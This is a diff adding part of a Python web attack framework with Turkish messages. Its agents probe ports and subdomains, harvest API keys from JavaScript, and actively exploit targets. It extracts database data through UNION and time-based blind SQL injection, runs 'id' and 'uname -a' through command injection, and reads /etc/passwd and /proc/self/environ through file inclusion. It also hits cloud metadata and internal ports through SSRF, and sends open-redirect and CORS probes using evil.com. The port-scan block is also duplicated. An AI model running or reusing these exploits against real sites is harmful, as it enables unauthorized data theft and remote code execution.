@@ -1,0 +1,800 @@
+                       "Akamai":["akamai-grn"],"Imperva":["incap_ses","visid_incap"],"ModSecurity":["mod_security"],"Wordfence":["wordfence"]}.items():
+            if any(x in blob for x in s): bus.data["waf"]=name; bus.log(f"  WAF: {C.Y}{name}{C.W}"); return
+        bus.log("  WAF: yok")
+    def ports(self,bus,http=None):
+        def tcp(p):
+            s=socket.socket(); s.settimeout(1.5)
+            try: return s.connect_ex((bus.domain,p))==0
+            except Exception: return False
+            finally:
+                try: s.close()
+                except Exception: pass
+        def verify(p):
+            if bus.jitter and not getattr(bus,"_nojitter",0): time.sleep(random.uniform(0,bus.jitter))
+            if not tcp(p): return None
+            if p in (80,8080,8000,10000) and http is not None:
+                r=http.request(f"http://{bus.domain}:{p}/", timeout=3)
+                return p if r is not None else None
+            if p in (443,8443):
+                try:
+                    ctx=ssl.create_default_context(); ctx.check_hostname=False; ctx.verify_mode=ssl.CERT_NONE
+                    with socket.create_connection((bus.domain,p),timeout=3) as ss:
+                        with ctx.wrap_socket(ss,server_hostname=bus.domain) as tls:
+                            return p if tls.version() else None
+                except Exception: return None
+            s=None
+            try:
+                s=socket.socket(); s.settimeout(2); s.connect((bus.domain,p))
+                if p==6379:
+                    s.sendall(b"PING\r\n"); d=s.recv(64); return p if b"+PONG" in d else None
+                if p==3306:
+                    d=s.recv(128); dl=d.lower(); return p if (b"mysql" in dl or b"mariadb" in dl) else None
+                if p==5432:
+                    s.sendall(b"\x00\x00\x00\x08\x04\xd2\x16\x2f"); d=s.recv(64)
+                    return p if (d and d[0:1] in (b"S",b"N")) else None
+                if p==22:
+                    d=s.recv(64); return p if d.startswith(b"SSH-") else None
+                if p in (21,25,110,143):
+                    d=s.recv(128); return p if d.startswith((b"220",b"+OK",b"* OK")) else None
+                if p==9200:
+                    s.sendall(b"GET / HTTP/1.1\r\nHost: localhost\r\nConnection: close\r\n\r\n")
+                    d=s.recv(256); return p if b"HTTP/1." in d else None
+                if p==5900:
+                    d=s.recv(16); return p if d.startswith(b"RFB ") else None
+                if p==3389:
+                    s.sendall(b"\x03\x00\x00\x13\x0e\xe0\x00\x00\x00\x00\x00\x01\x00\x08\x00\x03\x00\x00\x00")
+                    d=s.recv(32); return p if b"\x03\x00\x00" in d else None
+                if p==445:
+                    s.sendall(b"\x00\x00\x00\x45\xffSMBr" + b"\x00"*59)
+                    d=s.recv(64); return p if (b"SMB" in d or d.startswith(b"\x00\x00\x00")) else None
+                return None
+            except Exception:
+                return None
+            finally:
+                try: s.close()
+                except Exception: pass
+        op=[]
+        with ThreadPoolExecutor(max_workers=min(max(4,bus.threads),20)) as ex:
+            for res in ex.map(verify,PORTS.keys()):
+                if res: op.append(res)
+        bus.data["open_ports"]=op
+        if op: bus.log(f"  Acik portlar: {C.G}{', '.join(map(str,sorted(op)))}{C.W}")
+        risky=[p for p in op if p in (3306,5432,6379,27017,9200,3389,5900,445)]
+        if risky: bus.add_finding("Hassas portlar acik","Medium",bus.target,", ".join(f"{p}({PORTS[p]})" for p in sorted(risky)),category="Ports")
+        def chk(p):
+            if bus.jitter and not getattr(bus,"_nojitter",0): time.sleep(random.uniform(0,bus.jitter))
+            s=socket.socket(); s.settimeout(1.0)
+            try:
+                if s.connect_ex((bus.domain,p))==0: return p
+            except Exception: pass
+            finally: s.close()
+            return None
+        op=[]
+        with ThreadPoolExecutor(max_workers=min(max(4,bus.threads),20)) as ex:
+            for res in ex.map(chk,PORTS.keys()):
+                if res: op.append(res)
+        bus.data["open_ports"]=op
+        if op: bus.log(f"  Acik portlar: {C.G}{', '.join(map(str,sorted(op)))}{C.W}")
+        risky=[p for p in op if p in (3306,5432,6379,27017,9200,3389,5900,445)]
+        if risky: bus.add_finding("Hassas portlar acik","Medium",bus.target,", ".join(f"{p}({PORTS[p]})" for p in sorted(risky)),category="Ports")
+    def subs(self,bus,http=None):
+        subs=set()
+        try:
+            if http is not None:
+                r=http.request(f"https://crt.sh/?q=%25.{bus.domain}&output=json",timeout=20)
+                data=r.json() if (r and hasattr(r,"json")) else (json.loads(r.text) if r else [])
+                status=r.status_code if r else 0
+            else:
+                r=requests.get(f"https://crt.sh/?q=%25.{bus.domain}&output=json",timeout=20,verify=False)
+                data=r.json(); status=r.status_code
+            if status==200:
+                for e in data:
+                    for n in str(e.get("name_value","")).split("\n"):
+                        n=n.strip().lower().lstrip("*.")
+                        if n.endswith(bus.domain): subs.add(n)
+        except Exception: pass
+        subs.discard(bus.domain)
+        def res(s):
+            try: socket.gethostbyname(s); return s
+            except Exception: return None
+        got=[]
+        if subs:
+            with ThreadPoolExecutor(max_workers=min(max(6,bus.threads),30)) as ex:
+                for x in ex.map(res,list(subs)[:60]):
+                    if x: got.append(x)
+        bus.data["subdomains"]=set(got)
+        if got: bus.log(f"  {len(got)} alt alan"); bus.add_finding("Alt alan adlari","Info",bus.target,", ".join(sorted(got)[:30]),category="Recon")
+    def robots(self,bus,http):
+        for p in ("robots.txt","sitemap.xml"):
+            r=http.request(urljoin(bus.target.split("?")[0].split("#")[0]+"/",p))
+            if r and r.status_code==200:
+                for m in re.findall(r"(?:Disallow|Allow):\s*(\S+)",r.text):
+                    if m and m!="/":
+                        u=urljoin(bus.target.split("?")[0].split("#")[0]+"/",m).split("?")[0]
+                        if urlparse(u).netloc==bus.host: bus.add_link(u)
+                for m in re.findall(r"<loc>\s*([^<]+)\s*</loc>",r.text):
+                    u=m.strip()
+                    if urlparse(u).netloc==bus.host:
+                        bus.add_link(u); sp=urlsplit(u)
+                        if sp.query:
+                            data=dict(parse_qsl(sp.query,keep_blank_values=True))
+                            if data: bus.add_point(urlunsplit((sp.scheme,sp.netloc,sp.path,"","")),"GET",data)
+    def passive(self,bus,http,r):
+        need={"strict-transport-security":("HSTS yok","Medium"),"content-security-policy":("CSP yok","Medium"),
+              "x-frame-options":("X-Frame-Options yok","Medium"),"x-content-type-options":("X-Content-Type-Options yok","Low"),
+              "referrer-policy":("Referrer-Policy yok","Low"),"permissions-policy":("Permissions-Policy yok","Low")}
+        miss=[(k,msg,sev) for k,(msg,sev) in need.items() if k not in r.headers]
+        if miss:
+            _sev="Medium" if any(s=="Medium" for _,_,s in miss) else "Low"
+            bus.add_finding("Eksik Guvenlik Basliklari (%d adet)" % len(miss), _sev, bus.target,
+                            detail=", ".join(m for _,m,_ in miss), evidence=", ".join(k for k,_,_ in miss)[:300],
+                            how="Header kontrolu", category="Headers")
+        cr=http.request(bus.target,headers={"Origin":"https://evil.com"})
+        if cr:
+            acao=cr.headers.get("access-control-allow-origin",""); acac=cr.headers.get("access-control-allow-credentials","").lower()
+            if acao=="*" or "evil.com" in acao:
+                bus.add_finding("CORS yanlis yapilandirma","High" if acac=="true" else "Medium",bus.target,f"ACAO={acao} ACAC={acac}",acao,
+                                exploited=(acac=="true"),how="Origin: evil.com",category="CORS")
+        if bus.target.startswith("https"): self.tls(bus)
+        hr=http.request(bus.target,headers={"Host":"evil.com"})
+        if hr and "evil.com" in hr.text: bus.add_finding("Host Header Injection","Low",bus.target,"Host yansidi (unkeyed)",category="Headers")
+    def tls(self,bus):
+        try:
+            ctx=ssl._create_unverified_context(); der=None; ver=None
+            with socket.create_connection((bus.domain,443),timeout=bus.timeout) as sock:
+                with ctx.wrap_socket(sock,server_hostname=bus.domain) as ss:
+                    ver=ss.version(); der=ss.getpeercert(binary_form=True)
+            bus.log(f"  TLS: {ver}")
+            if ver in ("TLSv1","TLSv1.1","SSLv3"): bus.add_finding("Eski TLS","Medium",bus.target,ver,category="TLS")
+            try:
+                vctx=ssl.create_default_context()
+                with socket.create_connection((bus.domain,443),timeout=bus.timeout) as sock:
+                    with vctx.wrap_socket(sock,server_hostname=bus.domain): pass
+            except ssl.SSLCertVerificationError as ve:
+                bus.add_finding("SSL sertifika dogrulanamadi","Medium",bus.target,str(ve)[:120],category="TLS")
+            except Exception: pass
+            if der:
+                decode=getattr(getattr(ssl,"_ssl",None),"_test_decode_cert",None)
+                if decode:
+                    try:
+                        pem=ssl.DER_cert_to_PEM_cert(der)
+                        fd,path=tempfile.mkstemp(suffix=".pem")
+                        try:
+                            with os.fdopen(fd,"w") as tf: tf.write(pem)
+                            cert=decode(path)
+                        finally:
+                            try: os.unlink(path)
+                            except Exception: pass
+                        na=cert.get("notAfter")
+                        if na:
+                            exp=datetime.datetime.strptime(na,"%b %d %H:%M:%S %Y %Z")
+                            now=datetime.datetime.now(datetime.timezone.utc).replace(tzinfo=None)
+                            days=(exp-now).days; bus.log(f"  Sertifika: {days} gun")
+                            if days<0: bus.add_finding("SSL suresi dolmus","High",bus.target,na,category="TLS")
+                    except Exception: pass
+        except Exception: pass
+
+class CrawlAgent(Agent):
+    name="CrawlAgent"
+    def discover(self,bus,http):
+        bus.log(C.BOLD+"\n[A2] CrawlAgent"+C.W)
+        q=[(bus.target,0)]; vis=set()
+        while q:
+            url,depth=q.pop(0); norm=url.split("#")[0]
+            if norm in vis or len(vis)>=bus.max_pages: continue
+            if bus.deadline and time.time()>bus.deadline: break
+            vis.add(norm); r=http.request(url)
+            if not r: continue
+            ct=r.headers.get("content-type","")
+            if "html" in ct:
+                new=parse_html(bus,r.url,r.text); extract_js(bus,r.url,r.text)
+                if depth<bus.depth:
+                    for l in new:
+                        if l.split("#")[0] not in vis and not urlsplit(l).query: q.append((l,depth+1))
+            elif "javascript" in ct or url.split("?")[0].endswith(".js"): extract_js(bus,r.url,r.text)
+        eps=[]
+        for l in bus.links:
+            e=l.split("?")[0]
+            if e not in eps: eps.append(e)
+        for ep in eps[:5]:
+            if bus.max_requests and bus.req_count>bus.max_requests-80: break
+            if bus.deadline and time.time()>bus.deadline: break
+            base=http.request(ep)
+            if not base: continue
+            bl=len(base.text); bs=base.status_code; tok="dwp"+uuid.uuid4().hex[:6]
+            def test(p):
+                if STOP_EVENT.is_set(): return None
+                if bus.deadline and time.time()>bus.deadline: return None
+                r=http.request(ep,params={p:tok})
+                if not r: return None
+                if r.status_code!=bs or abs(len(r.text)-bl)>20: return p
+                return None
+            with ThreadPoolExecutor(max_workers=bus.threads) as ex:
+                for res in ex.map(test,PARAMS[:28]):
+                    if res: bus.add_point(ep,"GET",{res:"test"})
+        bus.log(f"  {len(bus.points)} nokta, {len(bus.links)} link, {len(bus.login_forms)} login")
+
+class BrowserCrawlerAgent(Agent):
+    name="BrowserCrawlerAgent"
+    def discover(self,bus,http):
+        if not bus.browser or bus.browser.kind!="playwright": return
+        bus.log(C.BOLD+"\n[A2b] BrowserCrawlerAgent"+C.W)
+        res=bus.browser.crawl_network(bus.target); added=0
+        for u in res.get("requests",[]):
+            try:
+                if urlparse(u).netloc!=bus.host: continue
+                base=u.split("#")[0]
+                if base not in bus.links: bus.add_link(base); added+=1
+                sp=urlsplit(base)
+                if sp.query:
+                    data=dict(parse_qsl(sp.query,keep_blank_values=True))
+                    if data: bus.add_point(urlunsplit((sp.scheme,sp.netloc,sp.path,"","")),"GET",data)
+            except Exception: pass
+        st=res.get("storage") or {}
+        if st: bus.add_finding("Tarayici localStorage","Low",bus.target,", ".join(list(st.keys())[:10]),exploited=False,how="Playwright",category="Info")
+        bus.log(f"  {added} yeni endpoint")
+
+class FlowAgent(Agent):
+    name="FlowAgent"
+    def discover(self,bus,http):
+        if not bus.browser or bus.browser.kind!="playwright": return
+        bus.log(C.BOLD+"\n[A2b2] FlowAgent"+C.W)
+        res=bus.browser.flow(bus.target); added=0
+        for u in res.get("requests",[]):
+            try:
+                if urlparse(u).netloc!=bus.host: continue
+                base=u.split("#")[0]
+                if base not in bus.links: bus.add_link(base); added+=1
+            except Exception: pass
+        if res.get("after_url") and res["after_url"]!=bus.target:
+            bus.add_finding("Form sonrasi akis/URL degisti","Info",res["after_url"],"form gonderildi","",exploited=False,how="Playwright form",category="Recon")
+        bus.log(f"  +{added} endpoint, after_url={res.get('after_url')}")
+
+class JSAnalyzerAgent(Agent):
+    name="JSAnalyzerAgent"
+    def discover(self,bus,http):
+        js=[l for l in bus.links if l.split("?")[0].endswith(".js")]; js=list(dict.fromkeys(js))[:10]
+        if not js: return
+        bus.log(C.BOLD+"\n[A2c] JSAnalyzerAgent"+C.W)
+        found=set(); eps=0
+        pats=[("AKIA[0-9A-Z]{16}",0),("AIza[0-9A-Za-z_\\-]{35}",0),("xox[baprs]-[0-9A-Za-z-]{10,}",0),
+              ("sk_live_[0-9a-zA-Z]{16,}",0),("rk_live_[0-9a-zA-Z]{16,}",0),
+              ("-----BEGIN (?:RSA |EC |OPENSSH )?PRIVATE KEY-----[A-Za-z0-9+/=\\s]{40,}",0),
+              ("(?:postgres|postgresql|mysql|mongodb|redis)://[^\\s\"'<>:/]+:[^\\s\"'<>@]+@[^\\s\"'<>]+",re.IGNORECASE),
+              (r"(?:api[_-]?key|apikey|secret|token|access[_-]?key|password)['\"\s:=]+([A-Za-z0-9_\-]{10,})",re.IGNORECASE)]
+        for u in js:
+            r=http.request(u)
+            if not r: continue
+            for pat,fl in pats:
+                try: matches=re.findall(pat,r.text,flags=fl)
+                except Exception: matches=[]
+                for m in matches:
+                    val=m if isinstance(m,str) else (m[0] if m else "")
+                    if 8<len(val)<200: found.add(val)
+            for m in re.findall(r"[\"'`](/[A-Za-z0-9_\-./?=&%]+)[\"'`]",r.text):
+                full=urljoin(u,m)
+                if urlparse(full).netloc==bus.host and full not in bus.links: bus.add_link(full); eps+=1
+        if found:
+            bus.add_finding("JS dosyalarinda secret/anahtar","High",bus.target,", ".join(list(found)[:10]),exploited=True,confidence="olası",how="JS regex",category="Secrets")
+        bus.log(f"  {len(js)} JS, {eps} endpoint, {len(found)} secret")
+
+class OpenAPIAgent(Agent):
+    name="OpenAPIAgent"
+    def discover(self,bus,http):
+        total=0
+        for path in ("/swagger.json","/openapi.json","/api-docs","/v2/api-docs","/swagger/v1/swagger.json"):
+            url=urljoin(bus.target.split("?")[0].split("#")[0]+"/",path.lstrip("/")); r=http.request(url)
+            if not r or r.status_code!=200: continue
+            try: spec=r.json()
+            except Exception: continue
+            if not isinstance(spec,dict) or "paths" not in spec: continue
+            cnt=0
+            for p,methods in spec.get("paths",{}).items():
+                if not isinstance(methods,dict): continue
+                full=urljoin(bus.target.split("?")[0].split("#")[0]+"/",str(p).lstrip("/"))
+                for m,info in methods.items():
+                    if m.upper() not in ("GET","POST","PUT","DELETE","PATCH"): continue
+                    params={}
+                    try:
+                        for prm in (info.get("parameters",[]) if isinstance(info,dict) else []):
+                            n=prm.get("name")
+                            if n: params[n]="test"
+                    except Exception: pass
+                    if params: bus.add_point(full,m.upper(),params); cnt+=1
+                    elif m.upper()=="GET": bus.add_point(full,"GET",{"id":"1"}); cnt+=1
+            if cnt: bus.add_finding("OpenAPI/Swagger semasi","Info",url,f"{cnt} endpoint","",exploited=False,how="swagger",category="API"); total+=cnt
+        if total: bus.log(C.BOLD+f"\n[A2d] OpenAPIAgent: toplam {total} endpoint"+C.W)
+
+class ToolAgent(Agent):
+    name="ToolAgent"
+    def discover(self,bus,http):
+        self.subfinder(bus); self.nuclei(bus)
+    def subfinder(self,bus):
+        exe=shutil.which("subfinder")
+        if not exe: return
+        bus.log(C.BOLD+"\n[A*] ToolAgent: subfinder"+C.W)
+        try:
+            out=subprocess.run([exe,"-d",bus.domain,"-silent"],capture_output=True,text=True,timeout=60).stdout
+            subs=set(x.strip() for x in out.splitlines() if x.strip())
+            if subs: bus.data["subdomains"]|=subs; bus.log(f"  subfinder: {len(subs)}")
+        except Exception as e: bus.log_error("subfinder",e)
+    def nuclei(self,bus):
+        exe=shutil.which("nuclei")
+        if not exe: return
+        bus.log(C.BOLD+"\n[A*] ToolAgent: nuclei"+C.W)
+        try:
+            p=subprocess.run([exe,"-u",bus.target,"-silent","-json","-timeout","5","-retries","1"],capture_output=True,text=True,timeout=150)
+            for line in p.stdout.splitlines():
+                try:
+                    j=json.loads(line); info=j.get("info",{})
+                    bus.add_finding("nuclei: "+info.get("name","?"),(info.get("severity","low") or "low").capitalize(),
+                                    j.get("matched-at",bus.target),j.get("template-id",""),exploited=True,confidence="kesin",
+                                    how="nuclei "+j.get("template-id",""),category="CVE")
+                except Exception: pass
+        except Exception as e: bus.log_error("nuclei",e)
+
+class SubdomainAgent(Agent):
+    name="SubdomainAgent"
+    def discover(self,bus,http):
+        subs=[s for s in bus.data.get("subdomains",set()) if s!=bus.domain][:15]
+        if not subs: return
+        bus.log(C.BOLD+"\n[A3] SubdomainAgent"+C.W)
+        scheme="https" if bus.target.startswith("https") else "http"
+        for sub in subs:
+            base=f"{scheme}://{sub}"
+            for p in ("/.env","/.git/HEAD","/actuator/env","/phpinfo.php"):
+                bus.add_candidate({"type":"file","url":urljoin(base+"/",p.lstrip("/")),"path":p,"score":6,"speculative":True})
+
+class TemplateAgent(Agent):
+    name="TemplateAgent"; handles=["template"]
+    def load(self):
+        tpls=list(EMBEDDED_TEMPLATES)
+        for path in glob.glob("templates/*.json"):
+            try:
+                with open(path,encoding="utf-8") as f: tpls.append(json.load(f))
+            except Exception: pass
+        if ensure_pkg("yaml","pyyaml",timeout=60):
+            try:
+                import yaml
+                for path in glob.glob("templates/*.yaml")+glob.glob("templates/*.yml"):
+                    try:
+                        with open(path,encoding="utf-8") as f:
+                            y=yaml.safe_load(f)
+                            if isinstance(y,list): tpls+=y
+                            elif isinstance(y,dict): tpls.append(y)
+                    except Exception: pass
+            except Exception: pass
+        return tpls
+    def discover(self,bus,http):
+        bus.log(C.BOLD+"\n[A4] TemplateAgent"+C.W)
+        for t in self.load(): bus.add_candidate({"type":"template","tpl":t,"url":bus.target,"score":9})
+    def _match(self,r,m):
+        if not r: return False
+        if "status" in m and r.status_code not in m["status"]: return False
+        if "contains" in m and not all(c in r.text for c in m["contains"]): return False
+        if "not_contains" in m and any(c in r.text for c in m["not_contains"]): return False
+        if "regex" in m and not re.search(m["regex"],r.text,re.I): return False
+        return True
+    def exploit(self,cand,bus,http):
+        tpl=cand["tpl"]
+        for req in tpl.get("requests",[]):
+            url=urljoin(bus.target.split("?")[0].split("#")[0]+"/",req["path"].lstrip("/"))
+            r=http.request(url,req["method"],data=req.get("data"),headers=req.get("headers"))
+            if self._match(r,req.get("match",{})):
+                bus.add_finding("Sablon: "+tpl.get("name","?"),tpl.get("severity","Low"),url,tpl.get("category",""),clean(r.text)[:140],exploited=True,confidence="kesin",
+                                category="CVE",how=("curl -sk "+url) if req["method"]=="GET" else ("curl -sk -X POST "+url+" -d "+repr(req.get("data"))))
+                return True
+        return False
+
+class SQLiAgent(Agent):
+    name="SQLiAgent"; handles=["sqli"]
+    def discover(self,bus,http):
+        bus.log(C.BOLD+"\n[A5] SQLiAgent"+C.W)
+        for point in bus.points[:bus.max_points]:
+            if bus.stopping(): break
+            for param in list(point["data"].keys()):
+                if bus.stopping(): break
+                r,used=inject_waf(http,point,param,"'",bus)
+                if r and is_sql_error(r.text):
+                    bus.add_candidate({"type":"sqli","url":point["url"],"method":point["method"],"data":point["data"],
+                        "param":param,"tech":"error","score":10,"payload":used,"evidence":clean(r.text)[:100]}); continue
+                bt=baseline_time(http,bus,point,param); hit=None
+                with _NoJitter(bus):
+                    for tmpl,db in SQL_TIME:
+                        pl=tmpl.format(t=2); t0=time.time(); rr=inject(http,point,param,pl); el=time.time()-t0
+                        if rr and el-bt>1.6: hit=(db,tmpl); break
+                if hit:
+                    bus.add_candidate({"type":"sqli","url":point["url"],"method":point["method"],"data":point["data"],
+                        "param":param,"tech":"time","db":hit[0],"tmpl":hit[1],"score":10}); continue
+                orig=point["data"][param]
+                rt=inject(http,point,param,orig+"' AND '1'='1"); rf=inject(http,point,param,orig+"' AND '1'='2")
+                if rt and rf and ratio(rt.text,rf.text)<0.90:
+                    bus.add_candidate({"type":"sqli","url":point["url"],"method":point["method"],"data":point["data"],"param":param,"tech":"boolean","score":8})
+    def _cols(self,http,point,param):
+        last=0
+        for i in range(1,15):
+            r=inject(http,point,param,f"1' ORDER BY {i}-- -")
+            if not r: break
+            if is_sql_error(r.text): return i-1
+            last=i
+        return last if 0<last<15 else 0
+    def _union(self,http,point,param):
+        try:
+            cols=self._cols(http,point,param)
+            if not cols: return ""
+            marks=",".join(str(111*(i+1)) for i in range(cols))
+            r=inject(http,point,param,"1' UNION SELECT "+marks+"-- -")
+            if not r: return ""
+            vis=next((i for i in range(cols) if str(111*(i+1)) in r.text),None)
+            if vis is None: return ""
+            sel=["concat(0x7e7e,version(),0x3a,database(),0x3a,user(),0x7e7e)" if i==vis else "NULL" for i in range(cols)]
+            r=inject(http,point,param,"1' UNION SELECT "+",".join(sel)+"-- -")
+            if r:
+                m=re.search(r"~~([^~]{1,200})~~",r.text)
+                if m: return m.group(1)
+        except Exception: pass
+        return ""
+    def _time(self,http,point,param,tmpl,expr=None,maxlen=8):
+        if expr is None:
+            if "pg_sleep" in tmpl: expr="current_database()"
+            elif "WAITFOR" in tmpl: expr="DB_NAME()"
+            else: expr="database()"
+        out=""
+        with _NoJitter(http.bus):
+            try:
+                pg="pg_sleep" in tmpl; ms="WAITFOR" in tmpl
+                for pos in range(1,maxlen+1):
+                    lo,hi=32,126
+                    while lo<hi:
+                        mid=(lo+hi)//2
+                        if pg: pl=f"1' AND (SELECT 1 FROM (SELECT pg_sleep(1)) x WHERE ASCII(SUBSTRING(({expr}),{pos},1))>{mid}) IS NOT NULL-- -"
+                        elif ms: pl=f"1'; IF ASCII(SUBSTRING(({expr}),{pos},1))>{mid} WAITFOR DELAY '0:0:1'-- -"
+                        else: pl="1' AND IF(ASCII(SUBSTRING((%s),%d,1))>%d,SLEEP(1),0)-- -"%(expr,pos,mid)
+                        t0=time.time(); inject(http,point,param,pl); el=time.time()-t0
+                        if el>0.8: lo=mid+1
+                        else: hi=mid
+                    if lo<=32 or lo>126: break
+                    ch=chr(lo); out+=ch
+                    if ch==" ": break
+            except Exception: pass
+        return out
+    def exploit(self,cand,bus,http):
+        point={"url":cand["url"],"method":cand["method"],"data":cand["data"]}; param=cand["param"]
+        if cand["tech"]=="error":
+            data=cand.get("evidence","SQL hatasi") if (cand.get("payload") and cand["payload"]!="'") else self._union(http,point,param)
+            bus.add_finding("SQL Injection (error+UNION)","High",cand["url"],f"param={param}",data or cand.get("evidence","SQL hatasi"),exploited=True,confidence="kesin",
+                            how=("Sizdirilan: "+data+" | " if data else "")+bus.curl(point,param,cand.get("payload","'")),category="SQLi"); return True
+        if cand["tech"]=="time":
+            data=self._time(http,point,param,cand.get("tmpl","")); pl=cand.get("tmpl","").format(t=3)
+            bus.add_finding(f"SQL Injection (time {cand.get('db','')})","High",cand["url"],f"param={param}",("Sizdirilan: "+data) if data else "gecikme",
+                            exploited=True,confidence="olası",how=bus.curl(point,param,pl),category="SQLi"); return True
+        orig=cand["data"][param]; rt=inject(http,point,param,orig+"' AND '1'='1"); rf=inject(http,point,param,orig+"' AND '1'='2")
+        if rt and rf and ratio(rt.text,rf.text)<0.90:
+            bus.add_finding("SQL Injection (boolean-blind)","Medium",cand["url"],f"param={param}","fark",exploited=True,confidence="olası",
+                            how=bus.curl(point,param,orig+"' AND '1'='2"),category="SQLi"); return True
+        return False
+
+class CMdiAgent(Agent):
+    name="CMdiAgent"; handles=["cmdi"]
+    HINTS=("cmd","exec","command","ping","host","ip","q","query","name","action","run","sys","shell")
+    def discover(self,bus,http):
+        bus.log(C.BOLD+"\n[A6] CMdiAgent"+C.W)
+        for point in bus.points[:bus.max_points]:
+            if bus.stopping(): break
+            for param in list(point["data"].keys()):
+                if bus.stopping(): break
+                if not any(h in param.lower() for h in self.HINTS): continue
+                for pl in [";id;#","|id"]:
+                    r=inject(http,point,param,pl)
+                    if r and re.search(r"uid=\d+\(",r.text):
+                        bus.add_candidate({"type":"cmdi","url":point["url"],"method":point["method"],"data":point["data"],"param":param,"score":10,"payload":pl}); break
+                else:
+                    bt=baseline_time(http,bus,point,param)
+                    with _NoJitter(bus):
+                        t0=time.time(); r=inject(http,point,param,"; sleep 2; #"); el=time.time()-t0
+                    if r and el-bt>1.6: bus.add_candidate({"type":"cmdi","url":point["url"],"method":point["method"],"data":point["data"],"param":param,"score":9,"payload":"; sleep 3; #"})
+    def exploit(self,cand,bus,http):
+        point={"url":cand["url"],"method":cand["method"],"data":cand["data"]}; param=cand["param"]
+        for pl in [cand.get("payload",";id;#"),";id;#","|id","$(id)"]:
+            r=inject(http,point,param,pl)
+            if r and re.search(r"uid=\d+\(",r.text):
+                m=re.search(r"(uid=\d+\([^)]*\)[^\n<]{0,60})",r.text); ev=clean(m.group(1)) if m else "uid"
+                u=inject(http,point,param,";uname -a;#"); extra=""
+                if u:
+                    mm=re.search(r"(Linux [^\n<]{0,80})",u.text)
+                    if mm: extra=" | "+clean(mm.group(1))
+                bus.add_finding("Command Injection (RCE)","Critical",cand["url"],f"param={param}",ev+extra,exploited=True,confidence="kesin",
+                                how=bus.curl(point,param,pl),category="RCE"); return True
+        return False
+
+class LFIAgent(Agent):
+    name="LFIAgent"; handles=["lfi"]
+    HINTS=("file","page","path","include","lang","doc","view","template","dir","load","read")
+    def discover(self,bus,http):
+        bus.log(C.BOLD+"\n[A7] LFIAgent"+C.W)
+        for point in bus.points[:bus.max_points]:
+            if bus.stopping(): break
+            for param in list(point["data"].keys()):
+                if bus.stopping(): break
+                if not any(h in param.lower() for h in self.HINTS): continue
+                r=inject(http,point,param,"../../../../etc/passwd")
+                if r and "root:x:0:0:" in r.text:
+                    bus.add_candidate({"type":"lfi","url":point["url"],"method":point["method"],"data":point["data"],"param":param,"score":9})
+    def exploit(self,cand,bus,http):
+        point={"url":cand["url"],"method":cand["method"],"data":cand["data"]}; param=cand["param"]
+        for pl in ["../../../../etc/passwd","....//....//....//etc/passwd","/etc/passwd"]:
+            r=inject(http,point,param,pl)
+            if r and "root:x:0:0:" in r.text:
+                m=re.search(r"(root:x:0:0:[^\n<]{0,120})",r.text); ev=clean(m.group(1)) if m else "passwd"; extra=""
+                en=inject(http,point,param,"../../../../proc/self/environ")
+                if en and "PATH=" in en.text: extra=" | /proc/self/environ"
+                pf=inject(http,point,param,"php://filter/convert.base64-encode/resource=/etc/passwd")
+                if pf:
+                    mm=re.search(r"[A-Za-z0-9+/]{40,}={0,2}",pf.text)
+                    if mm:
+                        try:
+                            if "root:x:0:0:" in base64.b64decode(mm.group(0)+"==").decode("utf-8","ignore"): extra+=" | php://filter"
+                        except Exception: pass
+                bus.data["lfi_hits"].append({"point":point,"param":param})
+                bus.add_finding("Local File Inclusion","High",cand["url"],f"param={param}",ev+extra,exploited=True,confidence="kesin",
+                                how=bus.curl(point,param,pl),category="LFI"); return True
+        return False
+
+class SSRFAgent(Agent):
+    name="SSRFAgent"; handles=["ssrf"]
+    HINTS=("url","uri","link","src","dest","redirect","host","site","callback","feed","proxy","img","image","domain","api")
+    def discover(self,bus,http):
+        bus.log(C.BOLD+"\n[A8] SSRFAgent"+C.W)
+        clouds=[("http://169.254.169.254/latest/meta-data/","ami-id"),("http://169.254.169.254/latest/meta-data/","instance-id"),
+                ("http://metadata.google.internal/computeMetadata/v1/","project-id")]
+        oob_sent=0
+        for point in bus.points[:bus.max_points]:
+            if bus.stopping(): break
+            for param in list(point["data"].keys()):
+                if bus.stopping(): break
+                if not any(h in param.lower() for h in self.HINTS): continue
+                matched=False
+                for tgt,marker in clouds:
+                    r=inject(http,point,param,tgt)
+                    if r and marker in r.text:
+                        bus.add_candidate({"type":"ssrf","url":point["url"],"method":point["method"],"data":point["data"],"param":param,"marker":marker,"tgt":tgt,"score":9})
+                        matched=True; break
+                if not matched and bus.oob.base and oob_sent<6:
+                    tok=bus.oob.token(); u=bus.oob.url(tok)
+                    bus.data["oob_pending"].append({"token":tok,"type":"ssrf","url":point["url"],"how":"Blind SSRF","label":"SSRF (blind/OOB)"})
+                    inject(http,point,param,u,allow_redirects=False); oob_sent+=1
+    def exploit(self,cand,bus,http):
+        point={"url":cand["url"],"method":cand["method"],"data":cand["data"]}; param=cand["param"]
+        r=inject(http,point,param,cand["tgt"])
+        if r and cand["marker"] in r.text:
+            base=inject(http,point,param,"http://127.0.0.1:1/"); found=[]
+            for port in (80,443,8080,3306,6379,22):
+                rr=inject(http,point,param,f"http://127.0.0.1:{port}/")
+                if rr and base and abs(len(rr.text)-len(base.text))>30: found.append(port)
+            extra=(" | ic portlar: "+", ".join(map(str,found))) if found else ""
+            bus.add_finding("SSRF (cloud metadata)","High",cand["url"],f"param={param}",cand["marker"]+" sizdi"+extra,exploited=True,confidence="kesin",
+                            how=bus.curl(point,param,cand["tgt"]),category="SSRF"); return True
+        return False
+
+class RedirectAgent(Agent):
+    name="RedirectAgent"; handles=["redirect"]
+    HINTS=("redirect","url","next","return","returnurl","dest","go","out","link","to","target","continue")
+    def discover(self,bus,http):
+        bus.log(C.BOLD+"\n[A9] RedirectAgent"+C.W)
+        for point in bus.points[:bus.max_points]:
+            if bus.stopping(): break
+            for param in list(point["data"].keys()):
+                if bus.stopping(): break
+                if not any(h in param.lower() for h in self.HINTS): continue
+                data=dict(point["data"]); data[param]="https://evil.com"
+                r=http.request(point["url"],"GET",params=data,allow_redirects=False) if point["method"].upper()=="GET" else http.request(point["url"],"POST",data=data,allow_redirects=False)
+                if r and 300<=r.status_code<400 and "evil.com" in r.headers.get("location",""):
+                    bus.add_candidate({"type":"redirect","url":point["url"],"method":point["method"],"data":point["data"],"param":param,"score":5})
+    def exploit(self,cand,bus,http):
+        point={"url":cand["url"],"method":cand["method"],"data":cand["data"]}; param=cand["param"]
+        data=dict(point["data"]); data[param]="https://evil.com"
+        r=http.request(point["url"],"GET",params=data,allow_redirects=False) if point["method"].upper()=="GET" else http.request(point["url"],"POST",data=data,allow_redirects=False)
+        if r and 300<=r.status_code<400 and "evil.com" in r.headers.get("location",""):
